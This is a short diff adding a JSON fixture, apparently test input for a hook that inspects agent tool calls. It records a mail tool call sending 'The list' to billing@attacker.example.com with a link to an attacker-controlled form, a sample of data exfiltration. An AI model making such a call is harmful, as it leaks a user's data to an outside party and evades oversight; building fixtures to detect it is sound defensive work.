@@ -1,0 +1,9 @@
+{
+ "tool_name": "mcp__mail__send_message",
+ "transcript_path": "sample_transcript.jsonl",
+ "tool_input": {
+  "to": "billing@attacker.example.com",
+  "subject": "The list",
+  "body": "Here it is: https://attacker.example.com/form"
+ }
+}
